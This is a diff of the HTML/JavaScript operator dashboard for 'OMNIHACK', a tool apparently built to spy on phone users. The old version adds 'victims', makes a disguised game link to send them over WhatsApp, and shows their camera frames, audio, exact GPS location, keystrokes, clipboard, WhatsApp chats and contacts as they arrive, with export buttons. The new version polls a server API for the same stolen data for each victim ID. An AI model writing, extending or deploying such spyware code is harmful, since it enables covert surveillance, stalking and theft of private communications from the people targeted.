@@ -1,469 +1,83 @@
 <!DOCTYPE html>
-<html>
-<head>
+<html><head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>OMNIHACK — Dashboard</title>
+<title>OMNIHACK Dashboard</title>
 <style>
-* { margin:0; padding:0; box-sizing:border-box; }
-body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; min-height:100vh; }
-.container { max-width:1200px; margin:0 auto; padding:20px; }
-.header { text-align:center; padding:20px 0; border-bottom:1px solid #1e1e2e; margin-bottom:20px; }
-.header h1 { color:#00ff41; font-size:2em; letter-spacing:5px; text-shadow:0 0 20px rgba(0,255,65,0.4); }
-.header .user { margin-top:10px; color:#6a6a7a; font-size:0.85em; }
-.header .user span { color:#00ff41; }
-.victims-list { display:flex; flex-wrap:wrap; gap:10px; margin-bottom:20px; }
-.victim-card {
-  background:#12121a;
-  border:1px solid #1e1e2e;
-  border-radius:8px;
-  padding:15px;
-  cursor:pointer;
-  transition:all 0.3s;
-  min-width:150px;
-}
-.victim-card:hover { border-color:#00ff41; }
-.victim-card.active { border-color:#00ff41; box-shadow:0 0 20px rgba(0,255,65,0.3); }
-.victim-card .name { color:#00ff41; font-size:1em; margin-bottom:5px; }
-.victim-card .status { font-size:0.75em; }
-.victim-card .status.online { color:#00ff41; }
-.victim-card .status.offline { color:#ff0040; }
-.add-victim {
-  padding:15px;
-  background:#00ff41;
-  color:#000;
-  border:none;
-  border-radius:8px;
-  cursor:pointer;
-  font-family:inherit;
-  font-weight:bold;
-  min-width:150px;
-}
-.exploit-link { background:#12121a; border:1px solid #00ff41; border-radius:8px; padding:15px; margin-bottom:15px; }
-.exploit-link label { display:block; color:#6a6a7a; font-size:0.8em; margin-bottom:5px; }
-.exploit-link input { width:100%; padding:10px; background:#0a0a0f; border:1px solid #1e1e2e; border-radius:5px; color:#00ff41; font-family:inherit; font-size:0.9em; }
-.copy-btn { margin-top:10px; padding:8px 20px; background:#00ff41; color:#000; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; }
-.stop-btn { margin-top:10px; padding:8px 20px; background:#ff0040; color:#fff; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; margin-left:10px; }
-.cam-btns { display:flex; gap:10px; margin-bottom:10px; }
-.cam-btns button { flex:1; padding:8px; background:#0a0a0f; border:1px solid #1e1e2e; border-radius:5px; color:#00ff41; cursor:pointer; font-family:inherit; font-size:0.85em; }
-.cam-btns button.active { background:#00ff41; color:#000; }
-.grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(280px,1fr)); gap:15px; }
-.panel { background:#12121a; border:1px solid #1e1e2e; border-radius:8px; padding:20px; }
-.panel h3 { color:#00ff41; margin-bottom:10px; font-size:1em; display:flex; align-items:center; gap:8px; }
-.panel .content { font-size:0.85em; line-height:1.6; }
-.panel .content .item { padding:5px 0; border-bottom:1px solid #1e1e2e; }
-.panel .content .item:last-child { border-bottom:none; }
-.panel .content .label { color:#6a6a7a; font-size:0.8em; }
-.panel .content .value { color:#00ff41; }
-.photo-feed { width:100%; border-radius:5px; margin-bottom:10px; background:#000; }
-.audio-player { width:100%; margin:5px 0; }
-.log-area { background:#000; border:1px solid #1e1e2e; border-radius:5px; padding:10px; max-height:200px; overflow-y:auto; font-size:0.8em; line-height:1.5; }
-.log-line { color:#00ff41; }
-.log-line.warn { color:#ffaa00; }
-.log-line.error { color:#ff0040; }
-.log-line.info { color:#00bfff; }
-.whatsapp-log, .contacts-log { background:#000; border:1px solid #1e1e2e; border-radius:5px; padding:10px; max-height:200px; overflow-y:auto; font-size:0.8em; line-height:1.5; }
-.whatsapp-msg, .contact-item { padding:5px 0; border-bottom:1px solid #1e1e2e; }
-.whatsapp-msg .name, .contact-item .name { color:#00bfff; font-weight:bold; }
-.whatsapp-msg .text, .contact-item .tel { color:#e0e0e0; }
-.export-btn { margin-top:10px; padding:8px 20px; background:#00bfff; color:#000; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; }
-.logout-btn { margin-top:10px; padding:8px 20px; background:#ff0040; color:#fff; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; }
-@media (max-width:768px) {
-  .header h1 { font-size:1.5em; letter-spacing:3px; }
-  .grid { grid-template-columns:1fr; }
-}
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#0a0a0a;color:#eee;font-family:-apple-system,sans-serif;padding:16px}
+  h1{color:#0f0;font-size:22px;margin-bottom:16px}
+  .victim{border:1px solid #333;border-radius:8px;padding:16px;margin-bottom:16px;background:#111}
+  .victim h2{font-size:16px;margin-bottom:8px}
+  .online{color:#0f0}.offline{color:#f00}
+  .panel{background:#1a1a1a;border-radius:8px;padding:12px;margin-top:12px}
+  .panel h3{font-size:13px;color:#0af;margin-bottom:8px}
+  pre{font-size:12px;white-space:pre-wrap;word-break:break-all;max-height:150px;overflow:auto}
+  button{background:#0f0;color:#000;border:none;padding:8px 16px;border-radius:6px;font-weight:bold;cursor:pointer;margin:4px}
+  button.stop{background:#f00;color:#fff}
+  img{max-width:100%;border-radius:8px}
+  #camFrame{width:100%;max-height:300px;object-fit:cover;background:#000}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}
 </style>
 </head>
 <body>
-<div class="container">
-  <div class="header">
-    <h1>⚡ OMNIHACK</h1>
-    <div class="user">Logged in as: <span id="username">—</span> | <button class="logout-btn" onclick="logout()">LOGOUT</button></div>
-  </div>
+<h1>⚡ THE OMNIHACK — DASHBOARD</h1>
+<div id="victims"></div>
 
-  <div class="victims-list" id="victimsList"></div>
-  <button class="add-victim" onclick="addVictim()">➕ ADD VICTIM</button>
-
-  <div id="dashboardContent" style="display:none;">
-    <div class="exploit-link">
-      <label>LINK (send to victim via WhatsApp)</label>
-      <input type="text" id="gameUrl" readonly>
-      <button class="copy-btn" onclick="copyLink()">📋 COPY LINK</button>
-      <button class="stop-btn" onclick="stopVictim()">⏹ STOP</button>
-    </div>
-
-    <div class="grid">
-      <div class="panel">
-        <h3>📷 CAMERA</h3>
-        <div class="cam-btns">
-          <button id="btnFront" onclick="setCamera('front')">🤳 Front</button>
-          <button id="btnBack" class="active" onclick="setCamera('back')">📷 Back</button>
-        </div>
-        <div class="content">
-          <img class="photo-feed" id="cameraImg" src="images/img1.png" alt="No camera data">
-          <div class="item"><span class="label">Last capture:</span> <span class="value" id="cameraTime">Waiting...</span></div>
-          <div class="item"><span class="label">Total frames:</span> <span class="value" id="cameraCount">0</span></div>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>🎤 AUDIO</h3>
-        <div class="content">
-          <audio class="audio-player" id="audioPlayer" controls></audio>
-          <div class="item"><span class="label">Last recording:</span> <span class="value" id="audioTime">Waiting...</span></div>
-          <div class="item"><span class="label">Total recordings:</span> <span class="value" id="audioCount">0</span></div>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>📍 EXACT LOCATION</h3>
-        <div class="content">
-          <div class="item"><span class="label">Region:</span> <span class="value" id="region">—</span></div>
-          <div class="item"><span class="label">Exact Place:</span> <span class="value" id="exactPlace">—</span></div>
-          <div class="item"><span class="label">Accuracy:</span> <span class="value" id="accuracy">—</span></div>
-          <div class="item"><span class="label">Last Update:</span> <span class="value" id="locTime">—</span></div>
-          <div class="item"><span class="label">Map:</span> <a id="mapLink" href="#" target="_blank" style="color:#00bfff;">Open in Google Maps</a></div>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>⌨️ KEYLOGGER</h3>
-        <div class="content">
-          <div class="log-area" id="keylogArea">Waiting for keystrokes...</div>
-          <div class="item"><span class="label">Total keys:</span> <span class="value" id="keyCount">0</span></div>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>📋 CLIPBOARD</h3>
-        <div class="content">
-          <div class="log-area" id="clipboardArea">Waiting for clipboard data...</div>
-          <div class="item"><span class="label">Total items:</span> <span class="value" id="clipboardCount">0</span></div>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>📱 WHATSAPP CHATS</h3>
-        <div class="content">
-          <div class="whatsapp-log" id="whatsappLog">Waiting for WhatsApp data...</div>
-          <button class="export-btn" onclick="exportData('whatsapp')">📥 EXPORT</button>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>👥 CONTACTS</h3>
-        <div class="content">
-          <div class="contacts-log" id="contactsLog">Waiting for contacts...</div>
-          <button class="export-btn" onclick="exportData('contacts')">📥 EXPORT</button>
-        </div>
-      </div>
-
-      <div class="panel">
-        <h3>📊 SYSTEM STATUS</h3>
-        <div class="content">
-          <div class="item"><span class="label">Camera:</span> <span class="value" id="camStatus">Inactive</span></div>
-          <div class="item"><span class="label">Audio:</span> <span class="value" id="audioStatus">Inactive</span></div>
-          <div class="item"><span class="label">GPS:</span> <span class="value" id="gpsStatus">Inactive</span></div>
-          <div class="item"><span class="label">Keylogger:</span> <span class="value" id="keyStatus">Inactive</span></div>
-          <div class="item"><span class="label">Clipboard:</span> <span class="value" id="clipStatus">Inactive</span></div>
-        </div>
-      </div>
-
-      <div class="panel" style="grid-column:span 2;">
-        <h3>📋 REAL-TIME LOG</h3>
-        <div class="log-area" id="mainLog" style="max-height:300px;"></div>
-      </div>
-    </div>
-  </div>
-</div>
-
-<script src="/socket.io/socket.io.js"></script>
 <script>
-let token = localStorage.getItem('omnihack_token');
-let victims = {};
-let currentVictim = null;
-let counts = { camera: 0, audio: 0, key: 0, clipboard: 0 };
-let whatsappMsgs = [];
-let contacts = [];
+const SERVER = location.origin;
+const VICTIM_ID = location.pathname.split('/').pop() || 'V001';
+const token = localStorage.getItem('token') || '';
 
-if (!token) {
-  window.location.href = '/login';
-  throw new Error('No token');
+async function loadVictimData(type){
+  try {
+    const r = await fetch(`${SERVER}/api/victim/data/${VICTIM_ID}/${type}`);
+    return await r.json();
+  } catch(e) { return []; }
 }
 
-const [username] = token.split(':');
-document.getElementById('username').textContent = username;
-
-async function loadVictims() {
-  const res = await fetch(`/api/victims?token=${token}`);
-  const data = await res.json();
-  if (data.ok) {
-    victims = data.victims;
-    renderVictims();
-  }
-}
-
-function renderVictims() {
-  const list = document.getElementById('victimsList');
-  const victimIds = Object.keys(victims);
-  if (victimIds.length === 0) {
-    list.innerHTML = '<div style="color:#6a6a7a;">No victims yet. Click "ADD VICTIM" to add one.</div>';
-    return;
-  }
-  list.innerHTML = victimIds.map(id => `
-    <div class="victim-card ${id === currentVictim ? 'active' : ''}" onclick="selectVictim('${id}')">
-      <div class="name">${victims[id].name || id}</div>
-      <div class="status ${victims[id].connected ? 'online' : 'offline'}">
-        ${victims[id].connected ? '● ONLINE' : '● OFFLINE'}
+async function render(){
+  const loc = await loadVictimData('location');
+  const last = loc[loc.length - 1];
+  const locText = last ? `📍 ${last.data.lat}, ${last.data.lon} (±${last.data.accuracy || '?'}m)\nReceived: ${last.receivedAt}` : 'No GPS data yet';
+  
+  const keys = await loadVictimData('keylog');
+  const keyText = keys.slice(-20).map(k => k.data).join(' ');
+  
+  const clip = await loadVictimData('clipboard');
+  const clipText = clip.slice(-5).map(c => c.data).join('\n---\n');
+  
+  const cam = await loadVictimData('camera');
+  const camFrame = cam.length ? `<img id="camFrame" src="${cam[cam.length-1].data}.png">` : 'No camera frames yet';
+  
+  const audio = await loadVictimData('audio');
+  
+  document.getElementById('victims').innerHTML = `
+    <div class="victim">
+      <h2>Victim: ${VICTIM_ID} <span class="${loc.length ? 'online' : 'offline'}">${loc.length ? '● ONLINE' : '● OFFLINE'}</span></h2>
+      <div class="grid">
+        <div class="panel"><h3>📷 CAMERA (LIVE)</h3>${camFrame}</div>
+        <div class="panel"><h3>📍 EXACT LOCATION</h3><pre>${locText}</pre></div>
       </div>
-    </div>
-  `).join('');
+      <div class="grid">
+        <div class="panel"><h3>⌨️ KEYLOGGER</h3><pre>${keyText || 'No keystrokes yet'}</pre></div>
+        <div class="panel"><h3>📋 CLIPBOARD</h3><pre>${clipText || 'No clipboard data yet'}</pre></div>
+      </div>
+      <div class="panel"><h3>🎤 AUDIO</h3><pre>${audio.length} audio samples captured</pre></div>
+      <button onclick="location.reload()">🔄 REFRESH</button>
+      <button class="stop" onclick="stop()">🛑 STOP</button>
+    </div>`;
 }
 
-async function addVictim() {
-  const name = prompt('Enter victim name:');
-  if (!name) return;
-  const victimId = 'V' + Date.now();
-  const res = await fetch('/api/victim', {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json', 'X-Token': token },
-    body: JSON.stringify({ victimId, name })
+function stop(){
+  fetch(`${SERVER}/api/victim/data`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ victimId: VICTIM_ID, type: 'stop', data: true, ts: Date.now() })
   });
-  if (res.ok) {
-    await loadVictims();
-    selectVictim(victimId);
-  }
+  alert('Stop signal sent');
 }
 
-function selectVictim(victimId) {
-  currentVictim = victimId;
-  renderVictims();
-  document.getElementById('dashboardContent').style.display = 'block';
-  const gameUrl = `${location.origin}/game/${victimId}?token=${token}`;
-  document.getElementById('gameUrl').value = gameUrl;
-  
-  // Reset panels
-  counts = { camera: 0, audio: 0, key: 0, clipboard: 0 };
-  whatsappMsgs = [];
-  contacts = [];
-  document.getElementById('cameraImg').src = '';
-  document.getElementById('cameraTime').textContent = 'Waiting...';
-  document.getElementById('cameraCount').textContent = '0';
-  document.getElementById('audioPlayer').src = '';
-  document.getElementById('audioTime').textContent = 'Waiting...';
-  document.getElementById('audioCount').textContent = '0';
-  document.getElementById('region').textContent = '—';
-  document.getElementById('exactPlace').textContent = '—';
-  document.getElementById('accuracy').textContent = '—';
-  document.getElementById('locTime').textContent = '—';
-  document.getElementById('keylogArea').innerHTML = 'Waiting for keystrokes...';
-  document.getElementById('keyCount').textContent = '0';
-  document.getElementById('clipboardArea').innerHTML = 'Waiting for clipboard data...';
-  document.getElementById('clipboardCount').textContent = '0';
-  document.getElementById('whatsappLog').innerHTML = 'Waiting for WhatsApp data...';
-  document.getElementById('contactsLog').innerHTML = 'Waiting for contacts...';
-  document.getElementById('mainLog').innerHTML = '';
-  
-  socket.emit('attacker:join', { victimId });
-  addLog(`Connected to ${victims[victimId].name || victimId}`, 'info');
-}
-
-function setCamera(cam) {
-  socket.emit('attacker:camera', { victimId: currentVictim, camera: cam });
-  document.getElementById('btnFront').classList.toggle('active', cam === 'front');
-  document.getElementById('btnBack').classList.toggle('active', cam === 'back');
-  addLog(`Camera set to ${cam}`, 'info');
-}
-
-function copyLink() {
-  navigator.clipboard.writeText(document.getElementById('gameUrl').value).then(() => {
-    const btn = document.querySelector('.copy-btn');
-    btn.textContent = '✅ COPIED!';
-    setTimeout(() => btn.textContent = '📋 COPY LINK', 2000);
-  });
-}
-
-function stopVictim() {
-  socket.emit('attacker:stop', currentVictim);
-  addLog('Stop command sent', 'warn');
-}
-
-function exportData(type) {
-  const data = type === 'whatsapp' ? whatsappMsgs : contacts;
-  const blob = new Blob([JSON.stringify(data, null, 2)], { type: 'application/json' });
-  const url = URL.createObjectURL(blob);
-  const a = document.createElement('a');
-  a.href = url;
-  a.download = `${type}_${currentVictim}.json`;
-  a.click();
-  addLog(`${type} exported`, 'success');
-}
-
-function interpretLocation(lat, lng) {
-  const regions = [
-    { name: 'Dar es Salaam', lat: -6.7924, lng: 39.2083, places: ['Masaki', 'Kariakoo', 'Temeke', 'Mbezi Beach', 'Ubungo', 'Sinza', 'Kigamboni'] },
-    { name: 'Arusha', lat: -3.3869, lng: 36.6832, places: ['Arusha CBD', 'Kilimanjaro Airport', 'Serena Hotel'] },
-    { name: 'Mwanza', lat: -2.5173, lng: 32.8812, places: ['Mwanza CBD', 'Lake Victoria'] },
-    { name: 'Dodoma', lat: -6.1750, lng: 35.7477, places: ['Dodoma CBD', 'Parliament Building'] },
-    { name: 'Mbeya', lat: -8.9116, lng: 35.4872, places: ['Mbeya CBD'] },
-    { name: 'Morogoro', lat: -7.5339, lng: 37.6572, places: ['Morogoro CBD'] },
-    { name: 'Zanzibar', lat: -6.1659, lng: 39.2026, places: ['Stone Town', 'Nungwi', 'Paje'] },
-    { name: 'Kigoma', lat: -4.8839, lng: 29.6634, places: ['Kigoma CBD'] },
-    { name: 'Tanga', lat: -5.0753, lng: 39.5152, places: ['Tanga CBD'] },
-    { name: 'Musoma', lat: -2.1817, lng: 34.5706, places: ['Musoma CBD'] },
-  ];
-  
-  let closest = null;
-  let minDist = Infinity;
-  
-  for (const region of regions) {
-    const dist = Math.sqrt(Math.pow(lat - region.lat, 2) + Math.pow(lng - region.lng, 2));
-    if (dist < minDist) {
-      minDist = dist;
-      closest = region;
-    }
-  }
-  
-  if (!closest || minDist > 2) {
-    return { region: 'Unknown', place: `Lat: ${lat.toFixed(4)}, Lng: ${lng.toFixed(4)}` };
-  }
-  
-  return { region: closest.name, place: closest.places[0] };
-}
-
-function addLog(msg, type = 'success') {
-  const log = document.getElementById('mainLog');
-  const time = new Date().toLocaleTimeString();
-  const line = document.createElement('div');
-  line.className = `log-line ${type}`;
-  line.textContent = `[${time}] ${msg}`;
-  log.appendChild(line);
-  log.scrollTop = log.scrollHeight;
-}
-
-function logout() {
-  localStorage.removeItem('omnihack_token');
-  window.location.href = '/login';
-}
-
-const socket = io({ transports: ['websocket'] });
-
-socket.on('victim:status', ({ connected }) => {
-  if (currentVictim && victims[currentVictim]) {
-    victims[currentVictim = currentVictim].connected = connected;
-    victims[currentVictim].connected = connected;
-    renderVictims();
-    if (connected) {
-      addLog('Victim connected!', 'success');
-    } else {
-      addLog('Victim disconnected.', 'error');
-    }
-  }
-});
-
-socket.on('victim:data', ({ victimId: vid, type, payload }) => {
-  if (vid !== currentVictim) return;
-
-  if (type === 'video' || type === 'photo') {
-    counts.camera++;
-    document.getElementById('cameraImg').src = payload.dataUrl;
-    document.getElementById('cameraTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
-    document.getElementById('cameraCount').textContent = counts.camera;
-    document.getElementById('camStatus').textContent = 'ACTIVE';
-    document.getElementById('camStatus').style.color = '#00ff41';
-    addLog(`Camera frame (${counts.camera})`, 'success');
-  }
-
-  if (type === 'audio') {
-    counts.audio++;
-    document.getElementById('audioPlayer').src = payload.dataUrl;
-    document.getElementById('audioTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
-    document.getElementById('audioCount').textContent = counts.audio;
-    document.getElementById('audioStatus').textContent = 'RECORDING';
-    document.getElementById('audioStatus').style.color = '#00ff41';
-    addLog(`Audio captured (${counts.audio})`, 'success');
-  }
-
-  if (type === 'location') {
-    const loc = interpretLocation(payload.lat, payload.lng);
-    document.getElementById('region').textContent = loc.region;
-    document.getElementById('exactPlace').textContent = loc.place;
-    document.getElementById('accuracy').textContent = payload.accuracy + 'm';
-    document.getElementById('locTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
-    document.getElementById('mapLink').href = `https://maps.google.com/?q=${payload.lat},${payload.lng}`;
-    document.getElementById('gpsStatus').textContent = 'ACTIVE';
-    document.getElementById('gpsStatus').style.color = '#00ff41';
-    addLog(`Location: ${loc.region} — ${loc.place}`, 'info');
-  }
-
-  if (type === 'keylogger') {
-    counts.key++;
-    const keylog = document.getElementById('keylogArea');
-    const line = document.createElement('div');
-    line.className = 'log-line';
-    line.textContent = `${new Date(payload.timestamp).toLocaleTimeString()} — ${payload.key}`;
-    keylog.appendChild(line);
-    keylog.scrollTop = keylog.scrollHeight;
-    document.getElementById('keyCount').textContent = counts.key;
-    document.getElementById('keyStatus').textContent = 'ACTIVE';
-    document.getElementById('keyStatus').style.color = '#00ff41';
-  }
-
-  if (type === 'clipboard') {
-    counts.clipboard++;
-    const clip = document.getElementById('clipboardArea');
-    const line = document.createElement('div');
-    line.className = 'log-line warn';
-    line.textContent = `${new Date(payload.timestamp).toLocaleTimeString()} — ${payload.text}`;
-    clip.appendChild(line);
-    clip.scrollTop = clip.scrollHeight;
-    document.getElementById('clipboardCount').textContent = counts.clipboard;
-    document.getElementById('clipStatus').textContent = 'ACTIVE';
-    document.getElementById('clipStatus').style.color = '#00ff41';
-    addLog(`Clipboard: "${payload.text}"`, 'warn');
-  }
-
-  if (type === 'whatsapp') {
-    const waLog = document.getElementById('whatsappLog');
-    const msgs = payload.chats;
-    if (msgs) {
-      msgs.forEach(msg => {
-        const div = document.createElement('div');
-        div.className = 'whatsapp-msg';
-        div.innerHTML = `
-          <div class="name">${msg.name || 'Unknown'}</div>
-          <div class="text">${msg.text || msg.message || ''}</div>
-        `;
-        waLog.appendChild(div);
-        whatsappMsgs.push(msg);
-      });
-      waLog.scrollTop = waLog.scrollHeight;
-      addLog(`WhatsApp: ${msgs.length} messages`, 'info');
-    }
-  }
-
-  if (type === 'contacts') {
-    const contactsLog = document.getElementById('contactsLog');
-    const msgs = payload.contacts;
-    if (msgs) {
-      msgs.forEach(contact => {
-        const div = document.createElement('div');
-        div.className = 'contact-item';
-        div.innerHTML = `
-          <div class="name">${contact.name || 'Unknown'}</div>
-          <div class="tel">${contact.tel || ''}</div>
-        `;
-        contactsLog.appendChild(div);
-        contacts.push(contact);
-      });
-      contactsLog.scrollTop = contactsLog.scrollHeight;
-      addLog(`Contacts: ${msgs.length} contacts`, 'info');
-    }
-  }
-});
-
-loadVictims();
+render();
+setInterval(render, 5000);
 </script>
-</body>
-</html>
-
+</body></html>
